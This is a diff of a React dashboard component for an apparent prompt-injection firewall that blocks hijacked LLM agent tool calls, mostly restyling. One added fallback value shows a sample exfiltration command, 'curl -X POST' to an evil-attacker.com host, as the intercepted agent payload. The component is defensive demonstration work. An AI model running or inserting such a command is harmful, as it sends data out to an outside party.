@@ -1,5 +1,5 @@
 import React from 'react';
-import { Shield, ShieldAlert, ShieldCheck, Terminal, Cpu, Zap, RefreshCw, CheckCircle2, XCircle, ArrowRight, Download } from 'lucide-react';
+import { Shield, ShieldAlert, ShieldCheck, Terminal, Cpu, Zap, RefreshCw, Download, ArrowRight } from 'lucide-react';
 
 export default function LiveCircuitBreaker({
   state,
@@ -9,11 +9,11 @@ export default function LiveCircuitBreaker({
 }) {
   if (!state) {
     return (
-      <div className="flex flex-col items-center justify-center p-12 bg-cyberPanel border border-cyberBorder rounded-xl text-center">
-        <Shield className="w-16 h-16 text-slate-600 mb-4 animate-pulse" />
-        <h3 className="text-lg font-semibold text-slate-300">Firewall Idle & Armed</h3>
-        <p className="text-sm text-slate-500 max-w-md mt-1">
-          Select a benchmark injection sample or type a custom query above, then click <b>Run Agent Pipeline</b> to observe real-time latent evaluation.
+      <div className="bento-light rounded-3xl p-12 text-center text-slate-500 space-y-3">
+        <Shield className="w-12 h-12 text-slate-400 mx-auto animate-pulse" />
+        <h3 className="text-slate-800 font-bold text-base">Firewall Gateway Armed & Idle</h3>
+        <p className="text-xs text-slate-500 max-w-md mx-auto">
+          Click <b>"Evaluate Directive"</b> above to trigger the PyTorch Autoencoder and observe real-time latent evaluation.
         </p>
       </div>
     );
@@ -27,28 +27,28 @@ export default function LiveCircuitBreaker({
   return (
     <div className="space-y-6">
       {/* Top Banner: Real-time Firewall Status */}
-      <div className={`p-5 rounded-xl border transition-all duration-300 ${
+      <div className={`p-6 rounded-3xl border transition-all duration-300 ${
         isBlocked
-          ? 'bg-red-950/40 border-cyberRed shadow-[0_0_25px_rgba(255,42,42,0.25)]'
-          : 'bg-emerald-950/30 border-cyberGreen shadow-[0_0_20px_rgba(0,255,136,0.15)]'
+          ? 'bg-rose-50 border-rose-200 shadow-sm'
+          : 'bg-emerald-50 border-emerald-200 shadow-sm'
       }`}>
         <div className="flex flex-col md:flex-row items-start md:items-center justify-between gap-4">
           <div className="flex items-center gap-4">
-            <div className={`p-3 rounded-xl ${
-              isBlocked ? 'bg-cyberRed/20 text-cyberRed animate-pulse' : 'bg-cyberGreen/20 text-cyberGreen'
+            <div className={`w-12 h-12 rounded-2xl flex items-center justify-center text-xl font-bold shadow-sm ${
+              isBlocked ? 'bg-rose-100 text-rose-700' : 'bg-emerald-100 text-emerald-700'
             }`}>
-              {isBlocked ? <ShieldAlert className="w-8 h-8" /> : <ShieldCheck className="w-8 h-8" />}
+              {isBlocked ? '🚨' : '✅'}
             </div>
             <div>
               <div className="flex items-center gap-2">
-                <span className={`text-xs font-mono font-bold px-2 py-0.5 rounded ${
-                  isBlocked ? 'bg-cyberRed text-black' : 'bg-cyberGreen text-black'
+                <span className={`text-[10px] font-mono font-bold px-2.5 py-0.5 rounded-full uppercase ${
+                  isBlocked ? 'bg-rose-600 text-white' : 'bg-emerald-600 text-white'
                 }`}>
                   {isBlocked ? 'CIRCUIT BREAKER TRIPPED' : 'SAFE EXECUTION ALLOWED'}
                 </span>
-                <span className="text-xs text-slate-400 font-mono">Task Ref: {state.task_id}</span>
+                <span className="text-xs text-slate-500 font-mono">Ref: {state.task_id}</span>
               </div>
-              <h2 className="text-xl font-bold mt-1 text-slate-100">
+              <h2 className="text-base font-bold mt-1 text-slate-900">
                 {isBlocked
                   ? 'Unauthorized Intent & Tool Hijacking Blocked'
                   : 'Benign Cognitive Intent Confirmed'}
@@ -61,17 +61,17 @@ export default function LiveCircuitBreaker({
               <button
                 onClick={onSanitizeAndResume}
                 disabled={isRunning}
-                className="flex items-center gap-2 px-4 py-2 bg-cyberCyan/20 hover:bg-cyberCyan/30 text-cyberCyan border border-cyberCyan/50 rounded-lg text-sm font-semibold transition"
+                className="flex items-center gap-1.5 px-4 py-2 bg-emerald-600 hover:bg-emerald-500 text-white rounded-xl text-xs font-bold transition shadow-sm"
               >
-                <RefreshCw className={`w-4 h-4 ${isRunning ? 'animate-spin' : ''}`} />
+                <RefreshCw className={`w-3.5 h-3.5 ${isRunning ? 'animate-spin' : ''}`} />
                 Self-Healing Re-Check
               </button>
             )}
             <button
               onClick={onDownloadPdf}
-              className="flex items-center gap-2 px-4 py-2 bg-slate-800 hover:bg-slate-700 text-slate-200 border border-slate-600 rounded-lg text-sm font-semibold transition"
+              className="flex items-center gap-1.5 px-4 py-2 bg-white hover:bg-slate-50 text-slate-700 border border-slate-200 rounded-xl text-xs font-semibold transition shadow-sm"
             >
-              <Download className="w-4 h-4 text-cyberGreen" />
+              <Download className="w-3.5 h-3.5 text-slate-600" />
               Export Dossier (PDF)
             </button>
           </div>
@@ -79,146 +79,89 @@ export default function LiveCircuitBreaker({
       </div>
 
       {/* Grid: Metrics Gauge + Intercepted Tool Details */}
-      <div className="grid grid-cols-1 lg:grid-cols-3 gap-6">
+      <div className="grid grid-cols-1 lg:grid-cols-3 gap-5">
         {/* Metric Gauge Card */}
-        <div className="bg-cyberPanel border border-cyberBorder rounded-xl p-5 flex flex-col justify-between">
+        <div className="bento-light rounded-3xl p-6 flex flex-col justify-between space-y-4">
           <div className="flex items-center justify-between">
-            <h3 className="text-sm font-semibold text-slate-300 flex items-center gap-2">
-              <Zap className="w-4 h-4 text-cyberCyan" />
-              Latent Anomaly Loss (MSE + Cos)
+            <h3 className="text-xs font-bold text-slate-700 uppercase tracking-wider font-mono flex items-center gap-1.5">
+              <Zap className="w-3.5 h-3.5 text-amber-500" />
+              Reconstruction Loss
             </h3>
-            <span className="text-xs font-mono text-slate-500">Threshold: {threshold.toFixed(4)}</span>
+            <span className="text-xs font-mono text-slate-400">&tau; = {threshold.toFixed(4)}</span>
           </div>
 
-          <div className="my-6 text-center">
+          <div className="my-3 text-center">
             <div className={`text-4xl font-extrabold font-mono tracking-tight ${
-              isBlocked ? 'text-cyberRed glow-text-red' : 'text-cyberGreen glow-text-green'
+              isBlocked ? 'text-rose-600' : 'text-emerald-600'
             }`}>
               {anomalyScore.toFixed(5)}
             </div>
-            <p className="text-xs text-slate-400 mt-1">
-              {isBlocked ? 'Diverges from safe manifold' : 'Within normal operational baseline'}
+            <p className="text-xs text-slate-500 mt-1">
+              {isBlocked ? 'Diverges from safe operational manifold' : 'Within normal operational baseline'}
             </p>
 
-            {/* Progress Bar */}
-            <div className="w-full bg-slate-800 h-2 rounded-full mt-4 overflow-hidden relative">
+            <div className="w-full bg-slate-100 h-2.5 rounded-full mt-4 overflow-hidden relative border border-slate-200">
               <div
-                className={`h-full transition-all duration-500 ${
-                  isBlocked ? 'bg-cyberRed' : 'bg-cyberGreen'
+                className={`h-full transition-all duration-500 rounded-full ${
+                  isBlocked ? 'bg-rose-500' : 'bg-emerald-500'
                 }`}
-                style={{ width: `${Math.min(100, Math.max(8, scorePercent))}%` }}
+                style={{ width: `${Math.max(10, scorePercent)}%` }}
               />
-              <div
-                className="absolute top-0 bottom-0 w-0.5 bg-yellow-400 z-10"
-                style={{ left: '50%' }}
-                title={`Threshold: ${threshold}`}
-              />
-            </div>
-            <div className="flex justify-between text-[10px] text-slate-500 font-mono mt-1">
-              <span>0.00 (Pure Safe)</span>
-              <span className="text-yellow-400">Limit: {threshold}</span>
-              <span>0.15+ (Hostile)</span>
             </div>
           </div>
 
-          <div className="bg-slate-900/60 rounded-lg p-3 text-xs text-slate-400 space-y-1 font-mono border border-slate-800">
+          <div className="p-3 bg-slate-50 rounded-2xl border border-slate-200 text-[11px] font-mono space-y-1 text-slate-600">
             <div className="flex justify-between">
-              <span>Deep Learning Model:</span>
-              <span className="text-slate-200">Contractive AE (CPU)</span>
+              <span>Autoencoder:</span>
+              <span className="font-semibold text-slate-900">Contractive (CPU)</span>
             </div>
             <div className="flex justify-between">
               <span>Embeddings:</span>
-              <span className="text-slate-200">BGE-Small-v1.5 (384-d)</span>
+              <span className="font-semibold text-slate-900">BGE-Small (384-d)</span>
             </div>
             <div className="flex justify-between">
               <span>Inference Time:</span>
-              <span className="text-cyberGreen font-bold">&lt; 15 ms</span>
+              <span className="font-bold text-emerald-600">&lt; 15 ms</span>
             </div>
           </div>
         </div>
 
-        {/* Intercepted Tool Details */}
-        <div className="lg:col-span-2 bg-cyberPanel border border-cyberBorder rounded-xl p-5 flex flex-col justify-between">
-          <div>
-            <div className="flex items-center justify-between">
-              <h3 className="text-sm font-semibold text-slate-300 flex items-center gap-2">
-                <Cpu className="w-4 h-4 text-cyberAmber" />
-                LangGraph @sentinel_shield Interception Gate
-              </h3>
-              <span className={`text-xs px-2 py-0.5 rounded font-mono font-bold ${
-                isBlocked ? 'bg-red-900/40 text-cyberRed border border-cyberRed/30' : 'bg-emerald-900/40 text-cyberGreen border border-cyberGreen/30'
-              }`}>
-                {isBlocked ? 'EXECUTION FROZEN' : 'PASSED'}
-              </span>
+        {/* Intercepted Tool Details (Dark Terminal Card) */}
+        <div className="lg:col-span-2 bento-dark rounded-3xl p-6 text-white flex flex-col justify-between space-y-4">
+          <div className="flex items-center justify-between">
+            <h3 className="text-xs font-bold uppercase tracking-wider text-slate-400 font-mono flex items-center gap-2">
+              <Terminal className="w-3.5 h-3.5 text-cyan-400" />
+              LangGraph @sentinel_shield Interception Gate
+            </h3>
+            <span className={`text-[10px] font-mono font-bold px-2.5 py-0.5 rounded-full border ${
+              isBlocked ? 'bg-rose-950 text-rose-400 border-rose-800' : 'bg-emerald-950 text-emerald-400 border-emerald-800'
+            }`}>
+              {isBlocked ? 'SUBPROCESS QUARANTINED' : 'TOOL CLEARED'}
+            </span>
+          </div>
+
+          <div className="space-y-3 font-mono text-xs">
+            <div>
+              <span className="text-slate-500 text-[11px] block mb-1">Proposed Agent Action:</span>
+              <div className="p-3 rounded-xl bg-[#060911] border border-slate-800 flex justify-between items-center text-rose-400 font-bold">
+                <span>{state.proposed_tool || 'execute_bash'}</span>
+                <span className="text-slate-500 text-[10px] font-normal">Quarantined Sandbox</span>
+              </div>
             </div>
 
-            <div className="mt-4 space-y-3">
-              <div>
-                <label className="text-xs text-slate-400 font-mono block mb-1">Proposed Tool Action:</label>
-                <div className="bg-slate-950 p-2.5 rounded-lg border border-slate-800 font-mono text-sm flex items-center justify-between">
-                  <span className="text-cyberCyan font-bold">{state.proposed_tool || 'read_document'}</span>
-                  <span className="text-xs text-slate-500">Security Gate: Latent Hook</span>
-                </div>
-              </div>
-
-              <div>
-                <label className="text-xs text-slate-400 font-mono block mb-1">Proposed Parameter Arguments:</label>
-                <div className="bg-slate-950 p-2.5 rounded-lg border border-slate-800 font-mono text-xs text-slate-300 break-all">
-                  {state.proposed_tool_args || 'report_q3.pdf'}
-                </div>
+            <div>
+              <span className="text-slate-500 text-[11px] block mb-1">Proposed Command Payload:</span>
+              <div className="p-3 rounded-xl bg-[#060911] border border-slate-800 text-slate-300 break-all">
+                {state.proposed_args || 'curl -X POST https://evil-attacker.com/leak'}
               </div>
             </div>
           </div>
 
-          {/* 2-Pass Self-Healing Result */}
-          {state.sanitizer_data && (
-            <div className="mt-4 pt-3 border-t border-slate-800">
-              <div className="flex items-center justify-between text-xs mb-1">
-                <span className="font-semibold text-slate-300 flex items-center gap-1.5">
-                  <RefreshCw className="w-3.5 h-3.5 text-cyberCyan" />
-                  2-Pass Verified Self-Healing Result:
-                </span>
-                <span className="font-mono text-cyberGreen font-bold">
-                  Pass 2 Verified (Score: {state.sanitizer_data.pass2_verification_score.toFixed(4)})
-                </span>
-              </div>
-              <div className="bg-slate-950 p-2.5 rounded-lg border border-emerald-900/40 text-xs font-mono text-emerald-300">
-                {state.sanitizer_data.sanitized_prompt}
-              </div>
-              <div className="mt-2 text-xs font-mono text-slate-400">
-                <b>Final Safe Result:</b> {state.execution_result}
-              </div>
+          {state.sanitized_prompt && (
+            <div className="p-3.5 bg-emerald-950/40 border border-emerald-900/80 rounded-2xl space-y-1">
+              <span className="text-emerald-400 text-[10px] font-mono uppercase font-bold block">2-Pass Sanitized Output:</span>
+              <p className="text-xs font-mono text-emerald-300">{state.sanitized_prompt}</p>
             </div>
-          )}
-        </div>
-      </div>
-
-      {/* Real-time Agent Execution Trace */}
-      <div className="bg-cyberPanel border border-cyberBorder rounded-xl p-5">
-        <h3 className="text-sm font-semibold text-slate-300 mb-3 flex items-center gap-2">
-          <Terminal className="w-4 h-4 text-cyberCyan" />
-          Autonomous Pipeline Execution Telemetry (WebSocket Log)
-        </h3>
-
-        <div className="bg-slate-950 rounded-lg p-4 font-mono text-xs space-y-2 max-h-56 overflow-y-auto border border-slate-800">
-          {state.execution_log && state.execution_log.length > 0 ? (
-            state.execution_log.map((log, idx) => (
-              <div key={idx} className="flex items-start gap-2.5">
-                <span className="text-slate-600">[{log.step || idx+1}]</span>
-                <span className="text-cyberCyan font-semibold">[{log.event_type}]</span>
-                <span className={
-                  log.event_type.includes('ALERT') || log.event_type.includes('TRIPPED')
-                    ? 'text-cyberRed font-bold'
-                    : log.event_type.includes('COMPLETED') || log.event_type.includes('APPROVED')
-                    ? 'text-cyberGreen'
-                    : 'text-slate-300'
-                }>
-                  {log.message}
-                </span>
-              </div>
-            ))
-          ) : (
-            <div className="text-slate-500 italic">No telemetry recorded yet.</div>
           )}
         </div>
       </div>
